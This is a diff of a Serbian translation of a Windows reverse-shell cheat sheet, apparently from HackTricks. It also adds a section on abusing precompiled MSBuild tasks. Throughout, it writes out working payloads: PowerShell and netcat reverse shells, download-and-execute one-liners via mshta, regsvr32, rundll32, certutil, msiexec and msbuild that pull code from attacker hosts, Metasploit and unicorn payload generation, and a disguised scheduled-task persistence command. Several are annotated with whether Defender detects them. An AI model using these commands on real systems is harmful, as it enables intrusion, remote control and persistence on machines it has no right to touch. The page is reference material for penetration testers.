@@ -1,13 +1,13 @@
-# <span class="translation-source-anchor" id="shells---windows"></span>Shellovi - Windows
+# <span class="translation-source-anchor" id="shells---windows"></span>Školjke – Windows
 
 {{#include ../../banners/hacktricks-training.md}}
 
-## Lolbas
+## LOLbas
 
-Stranica [lolbas-project.github.io](https://lolbas-project.github.io/) namenjena je Windows-u, baš kao što je [https://gtfobins.github.io/](https://gtfobins.github.io/) namenjena Linux-u.<sup>[[13]](#references)[[14]](#references)</sup>
-Windows za bezbednost procesa koristi pristupne tokene i privilegije, a Windows 11 uključuje i opcionalnu komandu `sudo`.<sup>[[11]](#references)[[12]](#references)</sup> Korisno je znati **kako** se neki **binarni fajlovi** mogu zloupotrebiti za obavljanje neočekivanih radnji, kao što je **izvršavanje proizvoljnog koda**.<sup>[[13]](#references)</sup>
+Stranica [lolbas-project.github.io](https://lolbas-project.github.io/) je namenjena za Windows, kao što je [https://gtfobins.github.io/](https://gtfobins.github.io/) namenjena za Linux.<sup>[[13]](#references)[[14]](#references)</sup>
+Windows koristi pristupne tokene i privilegije za bezbednost procesa, a Windows 11 uključuje i opcionu komandu `sudo`.<sup>[[11]](#references)[[12]](#references)</sup> Korisno je znati **kako** se neki **binarni fajlovi** mogu zloupotrebiti za izvršavanje neočekivanih radnji, kao što je **izvršavanje proizvoljnog koda**.<sup>[[13]](#references)</sup>
 
-Osnovni Windows payload-i za reverse shell prikupljeni u nastavku dokumentovani su i u varalicama HighOn.Coffee i PayloadsAllTheThings; prilagodite putanje i instalirane interpretere ciljnom sistemu.<sup>[[1]](#references)[[4]](#references)</sup>
+Osnovni Windows payload-i za obrnute ljuske navedeni u nastavku dokumentovani su i u priručnicima HighOn.Coffee i PayloadsAllTheThings; prilagodite putanje i instalirane interpretere ciljnom sistemu.<sup>[[1]](#references)[[4]](#references)</sup>
 
 ## NC
 
@@ -35,7 +35,7 @@ ncat -l <PORT eg.443> --ssl
 
 ## SBD
 
-**[sbd](https://www.kali.org/tools/sbd/) je prenosiva i bezbedna alternativa za Netcat**. Radi na sistemima sličnim Unix-u i na Win32. Zahvaljujući funkcijama kao što su snažno šifrovanje, izvršavanje programa, prilagodljivi izvorni portovi i neprekidno ponovno povezivanje, sbd pruža svestrano rešenje za TCP/IP komunikaciju. Korisnici Windows-a mogu da koriste verziju sbd.exe iz distribucije Kali Linux kao pouzdanu zamenu za Netcat.<sup>[[15]](#references)</sup>
+**[sbd](https://www.kali.org/tools/sbd/) je prenosiva i bezbedna alternativa za Netcat**. Radi na sistemima sličnim Unixu i na Win32. Zahvaljujući funkcijama kao što su snažno šifrovanje, izvršavanje programa, prilagodljivi izvorni portovi i neprekidno ponovno povezivanje, sbd pruža raznovrsno rešenje za TCP/IP komunikaciju. Korisnici Windowsa mogu da koriste verziju sbd.exe iz distribucije Kali Linux kao pouzdanu zamenu za Netcat.<sup>[[15]](#references)</sup>
 
 ```bash
 # Victims machine
@@ -96,7 +96,7 @@ openssl s_client -quiet -connect <ATTACKER_IP>:<PORT1>|/bin/bash|openssl s_clien
 openssl.exe s_client -quiet -connect <ATTACKER_IP>:<PORT1>|cmd.exe|openssl s_client -quiet -connect <ATTACKER_IP>:<PORT2>
 ```
 
-## Powershell
+## PowerShell
 
 ```bash
 powershell -exec bypass -c "(New-Object Net.WebClient).Proxy.Credentials=[Net.CredentialCache]::DefaultNetworkCredentials;iwr('http://10.2.0.5/shell.ps1')|iex"
@@ -106,22 +106,22 @@ echo IEX(New-Object Net.WebClient).DownloadString('http://10.10.14.13:8000/Power
 ```
 
 Proces koji obavlja mrežni poziv: **powershell.exe**\
-Payload upisan na disk: **NE** (_barem ne nigde gde sam mogao da ga pronađem pomoću procmon !_).<sup>[[5]](#references)</sup>
+Payload zapisan na disk: **NE** (_barem ne na lokaciji koju sam uspeo da pronađem pomoću procmon-a !_).<sup>[[5]](#references)</sup>
 
 ```bash
 powershell -exec bypass -f \\webdavserver\folder\payload.ps1
 ```
 
 Proces koji obavlja mrežni poziv: **svchost.exe**\
-Payload upisan na disk: **lokalna keš-memorija WebDAV klijenta**.<sup>[[5]](#references)</sup>
+Payload zapisan na disk: **lokalna keš memorija WebDAV klijenta**.<sup>[[5]](#references)</sup>
 
-**Jednolinijski primer:**
+**Ukratko:**
 
 ```bash
 $client = New-Object System.Net.Sockets.TCPClient("10.10.10.10",80);$stream = $client.GetStream();[byte[]]$bytes = 0..65535|%{0};while(($i = $stream.Read($bytes, 0, $bytes.Length)) -ne 0){;$data = (New-Object -TypeName System.Text.ASCIIEncoding).GetString($bytes,0, $i);$sendback = (iex $data 2>&1 | Out-String );$sendback2  = $sendback + "PS " + (pwd).Path + "> ";$sendbyte = ([text.encoding]::ASCII).GetBytes($sendback2);$stream.Write($sendbyte,0,$sendbyte.Length);$stream.Flush()};$client.Close()
 ```
 
-**Saznajte više o različitim PowerShell ljuskama na kraju ovog dokumenta**
+**Više informacija o različitim PowerShell školjkama potražite na kraju ovog dokumenta**
 
 ## Mshta
 
@@ -139,15 +139,15 @@ mshta http://webserver/payload.hta
 mshta \\webdavserver\folder\payload.hta
 ```
 
-#### <span class="translation-source-anchor" id="example-of-hta-psh-reverse-shell-use-hta-to-download-and-execute-ps-backdoor"></span>**Primer hta-psh reverse shell-a (koristite hta za preuzimanje i izvršavanje PS backdoor-a)**
+#### <span class="translation-source-anchor" id="example-of-hta-psh-reverse-shell-use-hta-to-download-and-execute-ps-backdoor"></span>**Primer obrnute ljuske hta-psh (koristite hta za preuzimanje i pokretanje PS backdoor-a)**
 
 ```xml
  <scRipt language="VBscRipT">CreateObject("WscrIpt.SheLL").Run "powershell -ep bypass -w hidden IEX (New-ObjEct System.Net.Webclient).DownloadString('http://119.91.129.12:8080/1.ps1')"</scRipt>
 ```
 
-**Možete veoma lako da preuzmete i izvršite Koadic zombija pomoću hta stagera**.<sup>[[3]](#references)</sup>
+**Možete veoma lako preuzeti i pokrenuti Koadic zombija pomoću hta stagera**.<sup>[[3]](#references)</sup>
 
-#### <span class="translation-source-anchor" id="hta-example"></span>hta primer
+#### <span class="translation-source-anchor" id="hta-example"></span>primer hta
 
 [**Odavde**](https://gist.github.com/Arno0x/91388c94313b70a9819088ddf760683f).<sup>[[7]](#references)</sup>
 
@@ -199,11 +199,11 @@ msf exploit(windows/misc/hta_server) > exploit
 Victim> mshta.exe //192.168.1.109:8080/5EEiDSd70ET0k.hta #The file name is given in the output of metasploit
 ```
 
-**Otkriva ga Defender**
+**Otkrio Defender**
 
 ## **Rundll32**
 
-[**Primer DLL-a „Hello World“**](https://github.com/carterjones/hello-world-dll)
+[**Primer DLL „Hello World“**](https://github.com/carterjones/hello-world-dll)
 
 - [Odavde](https://arno0x0x.wordpress.com/2017/11/20/windows-oneliners-to-download-remote-payload-and-execute-arbitrary-code/).<sup>[[5]](#references)</sup>
 
@@ -215,11 +215,11 @@ rundll32 \\webdavserver\folder\payload.dll,entrypoint
 rundll32.exe javascript:"\..\mshtml,RunHTMLApplication";o=GetObject("script:http://webserver/payload.sct");window.close();
 ```
 
-**Detektuje Defender**
+**Otkrio Defender**
 
 **Rundll32 - sct**
 
-Ponovo upotrebite skriptu prikazanu u odeljku [mshta - sct](#mshta-sct); njen početni komentar sadrži odgovarajući pokretač `rundll32.exe`.<sup>[[8]](#references)</sup>
+Ponovo upotrebite skriptlet prikazan u odeljku [mshta - sct](#mshta-sct); njegov početni komentar sadrži odgovarajući pokretač `rundll32.exe`.<sup>[[8]](#references)</sup>
 
 #### **Rundll32 - Metasploit**
 
@@ -252,14 +252,14 @@ regsvr32 /u /n /s /i:http://webserver/payload.sct scrobj.dll
 regsvr32 /u /n /s /i:\\webdavserver\folder\payload.sct scrobj.dll
 ```
 
-**Otkrio defanzivac**
+**Otkrio Defender**
 
-#### <span class="translation-source-anchor" id="regsvr32--arbitrary-dll-export-with-i-argument-gatekeeping--persistence"></span>Regsvr32 – proizvoljni izvoz DLL biblioteke sa argumentom /i (kontrola pristupa i održavanje postojanosti)
+#### <span class="translation-source-anchor" id="regsvr32--arbitrary-dll-export-with-i-argument-gatekeeping--persistence"></span>Regsvr32 – proizvoljni DLL izvoz sa argumentom /i (kontrola pristupa i postojanost)
 
-Pored učitavanja udaljenih scriptlet-ova (`scrobj.dll`), `regsvr32.exe` će učitati lokalni DLL i pozvati njegove izvoze `DllRegisterServer`/`DllUnregisterServer`. Prilagođeni učitavači često zloupotrebljavaju ovo za izvršavanje proizvoljnog koda uz prikrivanje među potpisanim LOLBin alatima. Dve napomene o taktikama primećene u praksi:<sup>[[6]](#references)</sup>
+Pored učitavanja udaljenih skriptleta (`scrobj.dll`), `regsvr32.exe` će učitati lokalnu DLL datoteku i pozvati njene izvoze `DllRegisterServer`/`DllUnregisterServer`. Prilagođeni učitavači često zloupotrebljavaju ovo za izvršavanje proizvoljnog koda, pritom se stapajući sa potpisanim LOLBin-om. Dve napomene o tehnikama primećene u praksi:<sup>[[6]](#references)</sup>
 
-- Argument za kontrolu pristupa: DLL se gasi osim ako se preko `/i:<arg>` ne prosledi određeni prekidač, npr. `/i:--type=renderer` za oponašanje Chromium procesa za iscrtavanje. Ovo smanjuje slučajno izvršavanje i otežava rad sandbox-ima.
-- Održavanje postojanosti: zakažite `regsvr32` da pokreće DLL tiho, sa visokim privilegijama i obaveznim argumentom `/i`, maskirajući ga kao zadatak programa za ažuriranje:
+- Uslovljavanje argumentom: DLL se zatvara osim ako se preko `/i:<arg>` ne prosledi određeni prekidač, npr. `/i:--type=renderer`, da bi se oponašala Chromium podređena komponenta za renderovanje. Time se smanjuje mogućnost slučajnog izvršavanja i otežava rad sandbox okruženjima.
+- Perzistencija: zakažite pokretanje `regsvr32` tako da izvrši DLL neprimetno i sa povišenim privilegijama, uz obavezni argument `/i`, maskirajući ga kao zadatak programa za ažuriranje:
   ```powershell
   Register-ScheduledTask \
     -Action (New-ScheduledTaskAction -Execute "regsvr32" -Argument "/s /i:--type=renderer \"%APPDATA%\Microsoft\SystemCertificates\<name>.dll\"") \
@@ -270,7 +270,7 @@ Pored učitavanja udaljenih scriptlet-ova (`scrobj.dll`), `regsvr32.exe` će uč
     -RunLevel Highest
   ```
 
-Pogledajte i: ClickFix varijanta koja prenosi sadržaj iz međuspremnika u PowerShell, priprema JS učitavač i kasnije uspostavlja postojanost pomoću `regsvr32`.<sup>[[6]](#references)</sup>
+Pogledajte i: ClickFix varijantu koja preuzima sadržaj iz ostave međuspremnika u PowerShell, priprema JS učitavač, a kasnije obezbeđuje perzistenciju pomoću `regsvr32`.<sup>[[6]](#references)</sup>
 {{#ref}}
 ../../generic-methodologies-and-resources/phishing-methodology/clipboard-hijacking.md
 {{#endref}}
@@ -306,7 +306,7 @@ run
 #You will be given the command to run in the victim: regsvr32 /s /n /u /i:http://10.2.0.5:8080/82j8mC8JBblt.sct scrobj.dll
 ```
 
-**Možete veoma lako da preuzmete i izvršite Koadic zombija koristeći stager regsvr**.<sup>[[3]](#references)</sup>
+**Možete veoma lako da preuzmete i izvršite Koadic zombija pomoću stagera regsvr**.<sup>[[3]](#references)</sup>
 
 ## Certutil
 
@@ -324,7 +324,7 @@ Preuzmite B64exe, dekodirajte ga i izvršite.<sup>[[5]](#references)</sup>
 certutil -urlcache -split -f http://webserver/payload.b64 payload.b64 & certutil -decode payload.b64 payload.exe & payload.exe
 ```
 
-**Otkriveno od strane Defendera**
+**Detektovao Defender**
 
 ## **Cscript/Wscript**
 
@@ -338,7 +338,7 @@ powershell.exe -c "(New-Object System.NET.WebClient).DownloadFile('http://10.2.0
 msfvenom -p cmd/windows/reverse_powershell lhost=10.2.0.5 lport=4444 -f vbs > shell.vbs
 ```
 
-**Detektovano od strane Defendera**
+**Detektovao Defender**
 
 ## PS-Bat
 
@@ -347,7 +347,7 @@ msfvenom -p cmd/windows/reverse_powershell lhost=10.2.0.5 lport=4444 -f vbs > sh
 ```
 
 Proces koji obavlja mrežni poziv: **svchost.exe**\
-Payload zapisan na disk: **lokalna keš-memorija WebDAV klijenta**.<sup>[[5]](#references)</sup>
+Sadržaj zapisan na disk: **lokalna keš-memorija WebDAV klijenta**.<sup>[[5]](#references)</sup>
 
 ```bash
 msfvenom -p cmd/windows/reverse_powershell lhost=10.2.0.5 lport=4444 > shell.bat
@@ -358,7 +358,7 @@ impacket-smbserver -smb2support kali `pwd`
 \\10.8.0.3\kali\shell.bat
 ```
 
-**Detektovano od strane Defendera**
+**Detektovao Defender**
 
 ## **MSIExec**
 
@@ -369,7 +369,7 @@ msfvenom -p windows/meterpreter/reverse_tcp lhost=10.2.0.5 lport=1234 -f msi > s
 python -m SimpleHTTPServer 80
 ```
 
-Žrtva:
+Victim:
 
 ```
 victim> msiexec /quiet /i \\10.2.0.5\kali\shell.msi
@@ -401,7 +401,7 @@ Primer xsl datoteke [odavde](https://gist.github.com/Arno0x/fa7eb036f6f45333be2d
 
 **Nije otkriveno**
 
-**Možete veoma lako da preuzmete i izvršite Koadic zombie koristeći stager wmic**.<sup>[[3]](#references)</sup>
+**Možete veoma lako da preuzmete i pokrenete Koadic zombi koristeći stager wmic**.<sup>[[3]](#references)</sup>
 
 ## Msbuild
 
@@ -411,8 +411,8 @@ Primer xsl datoteke [odavde](https://gist.github.com/Arno0x/fa7eb036f6f45333be2d
 cmd /V /c "set MB="C:\Windows\Microsoft.NET\Framework64\v4.0.30319\MSBuild.exe" & !MB! /noautoresponse /preprocess \\webdavserver\folder\payload.xml > payload.xml & !MB! payload.xml"
 ```
 
-Ovaj projekat opisuje MSBuildShell kao PowerShell host koji može da zaobiđe ograničenja liste dozvoljenih aplikacija i `powershell.exe` i obezbedi ljusku nalik PowerShell-u.<sup>[[16]](#references)</sup>\
-Samo ga preuzmite i izvršite: [https://raw.githubusercontent.com/Cn33liz/MSBuildShell/master/MSBuildShell.csproj](https://raw.githubusercontent.com/Cn33liz/MSBuildShell/master/MSBuildShell.csproj).<sup>[[16]](#references)</sup>
+Ovaj projekat opisuje MSBuildShell kao PowerShell host koji može da zaobiđe liste dozvoljenih aplikacija i ograničenja za `powershell.exe` i pruži ljusku nalik PowerShell-u.<sup>[[16]](#references)</sup>\
+Samo preuzmite ovo i pokrenite: [https://raw.githubusercontent.com/Cn33liz/MSBuildShell/master/MSBuildShell.csproj](https://raw.githubusercontent.com/Cn33liz/MSBuildShell/master/MSBuildShell.csproj).<sup>[[16]](#references)</sup>
 
 ```
 C:\Windows\Microsoft.NET\Framework\v4.0.30319\msbuild.exe MSBuildShell.csproj
@@ -420,17 +420,43 @@ C:\Windows\Microsoft.NET\Framework\v4.0.30319\msbuild.exe MSBuildShell.csproj
 
 **Nije otkriveno**
 
-Zlonamerni C# projekat takođe može da pokrene [MSBuild cilj u vreme dizajna kada se otvori u Visual Studio-u](../../desktop-application-security/visual-studio-project-msbuild-execution.md), pre nego što bilo ko eksplicitno pozove `MSBuild.exe` ili izgradi projekat.<sup>[[28]](#references)</sup>
+Zlonamerni C# projekat takođe može da pokrene [MSBuild cilj za vreme dizajna kada se otvori u Visual Studio-u](../../desktop-application-security/visual-studio-project-msbuild-execution.md), pre nego što bilo ko izričito pozove `MSBuild.exe` ili izgradi projekat.<sup>[[28]](#references)</sup>
+
+### <span class="translation-source-anchor" id="precompiled-net-tasks"></span>Unapred kompajlirani .NET zadaci
+
+Umesto ugrađivanja C# koda unutar projekta, registrujte **DLL sa unapred kompajliranim zadatkom** pomoću `UsingTask`.<sup>[[29]](#references)</sup> Referencirana klasa mora da implementira `Microsoft.Build.Framework.ITask`, najčešće tako što nasleđuje `Microsoft.Build.Utilities.Task` i nadjačava `Execute()`. Proizvoljan .NET DLL nije dovoljan.<sup>[[30]](#references)</sup>
+
+Netskope je dokumentovao sledeću datoteku projekta (`NovosUpdater.csproj`) uz preimenovanu Microsoft-om potpisanu .NET Framework MSBuild izvršnu datoteku (`NovosUpdater.exe`) i njen DLL sa zadatkom u direktorijumu u koji korisnik može da upisuje. Cilj poziva zadatak potpomognut DLL-om bez tela `CodeTaskFactory` sa ugrađenim kodom.<sup>[[31]](#references)</sup>
+
+```xml
+<?xml version="1.0" encoding="utf-8"?>
+<Project DefaultTargets="Default" ToolsVersion="4.0" xmlns="http://schemas.microsoft.com/developer/msbuild/2003">
+  <UsingTask TaskName="PhoneNumbers.Internal.DelegatingHandler" AssemblyFile="PhoneNumbers.dll" Runtime="CLR4" Architecture="*" />
+  <Target Name="Default">
+    <DelegatingHandler />
+  </Target>
+</Project>
+```
+
+Dokumentovani poziv koristi preimenovanu MSBuild izvršnu datoteku:<sup>[[31]](#references)</sup>
+
+```cmd
+NovosUpdater.exe /nologo NovosUpdater.csproj /nodereuse:false
+```
+
+**Učitavanje sklopa:** relativni `AssemblyFile` razrešava se u odnosu na direktorijum projektne datoteke ili datoteke targets koja definiše `UsingTask`, **a ne trenutni direktorijum ljuske**. Sama registracija ne učitava sklop. MSBuild ga učitava kada se zadatak prvi put upotrebi.<sup>[[29]](#references)</sup>
+
+**Vreme izvršavanja i arhitektura:** `Runtime="CLR4"` zahteva MSBuild za .NET Framework. MSBuild verzija za .NET koju koristi `dotnet build` ne može da pokreće zadatke `CLR4`. Ako pokrenuti mehanizam ne ispunjava zahtevano vreme izvršavanja ili arhitekturu, MSBuild može da koristi zaseban proces hosta zadataka umesto da zadatak izvršava unutar procesa.<sup>[[29]](#references)</sup>
 
 ## **CSC**
 
-Kompajlirajte C# kod na računaru žrtve.<sup>[[17]](#references)[[18]](#references)</sup>
+Kompajlirajte C# kod na žrtvinoj mašini.<sup>[[17]](#references)[[18]](#references)</sup>
 
 ```
 C:\Windows\Microsoft.NET\Framework64\v4.0.30319\csc.exe /unsafe /out:shell.exe shell.cs
 ```
 
-Možete preuzeti osnovni C# reverse shell odavde: [https://gist.github.com/BankSecurity/55faad0d0c4259c623147db79b2a83cc](https://gist.github.com/BankSecurity/55faad0d0c4259c623147db79b2a83cc)
+Ovde možete da preuzmete osnovnu obratnu ljusku za C#: [https://gist.github.com/BankSecurity/55faad0d0c4259c623147db79b2a83cc](https://gist.github.com/BankSecurity/55faad0d0c4259c623147db79b2a83cc)
 
 **Nije otkriveno**
 
@@ -442,7 +468,7 @@ Možete preuzeti osnovni C# reverse shell odavde: [https://gist.github.com/BankS
 C:\Windows\Microsoft.NET\Framework64\v4.0.30319\regasm.exe /u \\webdavserver\folder\payload.dll
 ```
 
-**Nisam ovo isprobao**
+**Nisam probao**
 
 [**https://gist.github.com/Arno0x/71ea3afb412ec1a5490c657e58449182**](https://gist.github.com/Arno0x/71ea3afb412ec1a5490c657e58449182).<sup>[[2]](#references)</sup>
 
@@ -454,7 +480,7 @@ C:\Windows\Microsoft.NET\Framework64\v4.0.30319\regasm.exe /u \\webdavserver\fol
 odbcconf /s /a {regsvr \\webdavserver\folder\payload_dll.txt}
 ```
 
-**Nisam isprobao**
+**Nisam probao**
 
 [**https://gist.github.com/Arno0x/45043f0676a55baf484cbcd080bbf7c2**](https://gist.github.com/Arno0x/45043f0676a55baf484cbcd080bbf7c2).<sup>[[2]](#references)</sup>
 
@@ -464,37 +490,37 @@ odbcconf /s /a {regsvr \\webdavserver\folder\payload_dll.txt}
 
 [https://github.com/samratashok/nishang](https://github.com/samratashok/nishang)
 
-U fascikli **Shells** nalazi se mnogo različitih ljuski. Da biste preuzeli i izvršili _Invoke-PowerShellTcp.ps1_, napravite kopiju skripte i dodajte na kraj datoteke:<sup>[[19]](#references)</sup>
+U fascikli **Shells** nalazi se mnogo različitih ljuski. Da biste preuzeli i izvršili Invoke-_PowerShellTcp.ps1_ , napravite kopiju skripte i dodajte na kraj datoteke:<sup>[[19]](#references)</sup>
 
 ```
 Invoke-PowerShellTcp -Reverse -IPAddress 10.2.0.5 -Port 4444
 ```
 
-Počnite da poslužujete skriptu putem veb-servera i izvršite je na strani žrtve:<sup>[[19]](#references)[[20]](#references)[[21]](#references)</sup>
+Pokrenite posluživanje skripte na veb-serveru i izvršite je na strani žrtve:<sup>[[19]](#references)[[20]](#references)[[21]](#references)</sup>
 
 ```
 powershell -exec bypass -c "iwr('http://10.11.0.134/shell2.ps1')|iex"
 ```
 
-Defender ga (još uvek, 4. 3. 2019.) ne prepoznaje kao zlonameran kod.
+Defender je ne otkriva kao zlonameran kod (još uvek, 4. 3. 2019).
 
-**TODO: Proveriti druge Nishang shell-ove**
+**TODO: Proverite ostale Nishang ljuske**
 
 ### **PS-Powercat**
 
 [**https://github.com/besimorhino/powercat**](https://github.com/besimorhino/powercat)
 
-Preuzmite ga, pokrenite veb-server, pokrenite listener i izvršite ga na strani žrtve:<sup>[[22]](#references)</sup>
+Preuzmite skriptu, pokrenite veb-server i slušaoca, pa je izvršite na strani žrtve:<sup>[[22]](#references)</sup>
 
 ```
  powershell -exec bypass -c "iwr('http://10.2.0.5/powercat.ps1')|iex;powercat -c 10.2.0.5 -p 4444 -e cmd"
 ```
 
-Defender ga još ne detektuje kao zlonameran kod (3/04/2019).
+Defender je ne otkriva kao zlonameran kod (još uvek, 4. 3. 2019).
 
-**Ostale opcije koje nudi powercat:**
+**Druge mogućnosti koje nudi powercat:**
 
-Bind shell-ovi, reverse shell (TCP, UDP, DNS), preusmeravanje porta, otpremanje/preuzimanje, generisanje payload-ova, posluživanje datoteka...<sup>[[22]](#references)</sup>
+Ljuske sa povezivanjem, obrnute ljuske (TCP, UDP, DNS), preusmeravanje portova, otpremanje/preuzimanje, generisanje korisnih sadržaja, posluživanje datoteka...<sup>[[22]](#references)</sup>
 
 ```
 Serve a cmd Shell:
@@ -517,57 +543,57 @@ Start A Persistent Server That Serves a File:
 
 [https://github.com/EmpireProject/Empire](https://github.com/EmpireProject/Empire)
 
-Napravite PowerShell pokretač, sačuvajte ga u datoteci, a zatim ga preuzmite i izvršite.<sup>[[23]](#references)[[26]](#references)[[27]](#references)</sup>
+Napravite PowerShell pokretač, sačuvajte ga u datoteku, a zatim ga preuzmite i izvršite.<sup>[[23]](#references)[[26]](#references)[[27]](#references)</sup>
 
 ```
 powershell -exec bypass -c "iwr('http://10.2.0.5/launcher.ps1')|iex;powercat -c 10.2.0.5 -p 4444 -e cmd"
 ```
 
-**Detektovano kao zlonameran kod**
+**Otkriveno kao zlonameran kod**
 
 ### MSF-Unicorn
 
 [https://github.com/trustedsec/unicorn](https://github.com/trustedsec/unicorn)
 
-Napravite PowerShell verziju Metasploit backdoor-a pomoću alata unicorn.<sup>[[24]](#references)</sup>
+Pomoću alata unicorn napravite PowerShell verziju Metasploit pozadinskih vrata.<sup>[[24]](#references)</sup>
 
 ```
 python unicorn.py windows/meterpreter/reverse_https 10.2.0.5 443
 ```
 
-Pokrenite msfconsole pomoću kreiranog resursa:<sup>[[24]](#references)</sup>
+Pokrenite msfconsole sa kreiranim resursom:<sup>[[24]](#references)</sup>
 
 ```
 msfconsole -r unicorn.rc
 ```
 
-Pokrenite veb server koji servira datoteku _powershell_attack.txt_ i izvršite na žrtvi:<sup>[[24]](#references)</sup>
+Pokrenite veb-server koji služi datoteku _powershell_attack.txt_ i izvršite na žrtvi:<sup>[[24]](#references)</sup>
 
 ```
 powershell -exec bypass -c "iwr('http://10.2.0.5/powershell_attack.txt')|iex"
 ```
 
-**Otkriveno kao zlonameran kod**
+**Detektovano kao zlonameran kod**
 
-## <span class="translation-source-anchor" id="more"></span>Više
+## <span class="translation-source-anchor" id="more"></span>Još
 
-[PS>Attack](https://github.com/jaredhaight/PSAttack) PS konzola sa unapred učitanim ofanzivnim PS modulima (šifrovana)\
+[PS>Attack](https://github.com/jaredhaight/PSAttack) PS konzola sa unapred učitanim ofanzivnim PS modulima (šifrovano)\
 [https://gist.github.com/NickTyrer/92344766f1d4d48b15687e5e4bf6f9](https://gist.github.com/NickTyrer/92344766f1d4d48b15687e5e4bf6f93c)[\
-[WinPWN](https://github.com/SecureThisShit/WinPwn) PS konzola sa ofanzivnim PS modulima i detekcijom proxy-ja (IEX).<sup>[[25]](#references)</sup>
+WinPWN](https://github.com/SecureThisShit/WinPwn) PS konzola sa nekim ofanzivnim PS modulima i detekcijom proksi servera (IEX).<sup>[[25]](#references)</sup>
 
 ## <span class="translation-source-anchor" id="references"></span>Literatura
 
-- [1] [Podsetnik za Reverse Shell: PHP, ASP, Netcat, Bash i Python](https://highon.coffee/blog/reverse-shell-cheat-sheet/)
-- [2] [Arno0x-ovi GitHub Gists](https://gist.github.com/Arno0x)
-- [3] [Koadic – COM komandni i kontrolni okvir](https://www.hackingarticles.in/koadic-com-command-control-framework/)
-- [4] [Podsetnik za Reverse Shell - PayloadsAllTheThings](https://github.com/swisskyrepo/PayloadsAllTheThings/blob/master/Methodology%20and%20Resources/Reverse%20Shell%20Cheatsheet.md)
-- [5] [Windows jednolinijske komande za preuzimanje udaljenog payload-a i izvršavanje proizvoljnog koda](https://arno0x0x.wordpress.com/2017/11/20/windows-oneliners-to-download-remote-payload-and-execute-arbitrary-code/)
-- [6] [Check Point Research – Iza zavese Pure: od RAT-a, preko generatora, do programera](https://research.checkpoint.com/2025/under-the-pure-curtain-from-rat-to-builder-to-coder/)
-- [7] [calc.hta – primer obrnutog izvršavanja HTA datoteke (Arno0x gist)](https://gist.github.com/Arno0x/91388c94313b70a9819088ddf760683f)
-- [8] [scriptlet.sct – primer scriptlet-a za mshta/rundll32 (Arno0x gist)](https://gist.github.com/Arno0x/e472f58f3f9c8c0c941c83c58f254e17)
-- [9] [regsvr32.sct – primer scriptlet-a za Regsvr32 (Arno0x gist)](https://gist.github.com/Arno0x/81a8b43ac386edb7b437fe1408b15da1)
+- [1] [Vodič za povratnu komandnu ljusku: PHP, ASP, Netcat, Bash i Python](https://highon.coffee/blog/reverse-shell-cheat-sheet/)
+- [2] [Arno0x-ovi GitHub Gistovi](https://gist.github.com/Arno0x)
+- [3] [Koadic – COM okvir za komandovanje i kontrolu](https://www.hackingarticles.in/koadic-com-command-control-framework/)
+- [4] [Podsetnik za obrnuti shell – PayloadsAllTheThings](https://github.com/swisskyrepo/PayloadsAllTheThings/blob/master/Methodology%20and%20Resources/Reverse%20Shell%20Cheatsheet.md)
+- [5] [Windows jednolinijske komande za preuzimanje udaljenog sadržaja i izvršavanje proizvoljnog koda](https://arno0x0x.wordpress.com/2017/11/20/windows-oneliners-to-download-remote-payload-and-execute-arbitrary-code/)
+- [6] [Check Point Research – Iza čiste zavese: od RAT-a preko alata za pravljenje do programera](https://research.checkpoint.com/2025/under-the-pure-curtain-from-rat-to-builder-to-coder/)
+- [7] [calc.hta – primer obrnutog izvršavanja HTA (Arno0x gist)](https://gist.github.com/Arno0x/91388c94313b70a9819088ddf760683f)
+- [8] [scriptlet.sct – primer scriptleta za mshta/rundll32 (Arno0x gist)](https://gist.github.com/Arno0x/e472f58f3f9c8c0c941c83c58f254e17)
+- [9] [regsvr32.sct – primer scriptleta za Regsvr32 (Arno0x gist)](https://gist.github.com/Arno0x/81a8b43ac386edb7b437fe1408b15da1)
 - [10] [wmic.xsl – primer XSL stilskog lista za WMIC (Arno0x gist)](https://gist.github.com/Arno0x/fa7eb036f6f45333be2d6d2fd075d6a7)
-- [11] [Tokeni pristupa – Win32 aplikacije (Microsoft Learn)](https://learn.microsoft.com/en-us/windows/win32/secauthz/access-tokens)
+- [11] [Pristupni tokeni – Win32 aplikacije (Microsoft Learn)](https://learn.microsoft.com/en-us/windows/win32/secauthz/access-tokens)
 - [12] [Sudo za Windows (Microsoft Learn)](https://learn.microsoft.com/en-us/windows/advanced-settings/sudo/)
 - [13] [LOLBAS](https://lolbas-project.github.io/)
 - [14] [GTFOBins](https://gtfobins.github.io/)
@@ -579,11 +605,14 @@ powershell -exec bypass -c "iwr('http://10.2.0.5/powershell_attack.txt')|iex"
 - [20] [Invoke-WebRequest (Microsoft Learn)](https://learn.microsoft.com/en-us/powershell/module/Microsoft.PowerShell.Utility/Invoke-WebRequest?view=powershell-5.1)
 - [21] [Invoke-Expression (Microsoft Learn)](https://learn.microsoft.com/en-us/powershell/module/microsoft.powershell.utility/invoke-expression?view=powershell-7.5)
 - [22] [powercat](https://github.com/besimorhino/powercat)
-- [23] [Empire (arhivirano spremište)](https://github.com/EmpireProject/Empire)
+- [23] [Empire (arhivirani repozitorijum)](https://github.com/EmpireProject/Empire)
 - [24] [Unicorn](https://github.com/trustedsec/unicorn)
 - [25] [WinPwn](https://github.com/SecureThisShit/WinPwn)
 - [26] [Empire Wiki](https://bc-security.gitbook.io/empire-wiki/)
-- [27] [multi_generate_agent | Empire Wiki](https://bc-security.gitbook.io/empire-wiki/stagers/multi_generate_agent)
-- [28] [Unit 42 - Kampanja Blinder Tunnel cilja iračku infrastrukturu](https://unit42.paloaltonetworks.com/blinder-tunnel-targets-critical-infrastructure/)
+- [27] [multi_generate_agent | Empire Viki](https://bc-security.gitbook.io/empire-wiki/stagers/multi_generate_agent)
+- [28] [Jedinica 42 - kampanja Blinder Tunnel cilja iračku infrastrukturu](https://unit42.paloaltonetworks.com/blinder-tunnel-targets-critical-infrastructure/)
+- [29] [Microsoft Learn - Element UsingTask (MSBuild)](https://learn.microsoft.com/en-us/visualstudio/msbuild/usingtask-element-msbuild?view=visualstudio)
+- [30] [Microsoft Learn - Pisanje zadataka za MSBuild](https://learn.microsoft.com/en-us/visualstudio/msbuild/task-writing?view=visualstudio)
+- [31] [Netskope Threat Labs – Unutar novog lanca PavinLoadera](https://threatlabs.netskope.com/blog/2026/11/inside-pavinloader)
 
 {{#include ../../banners/hacktricks-training.md}}
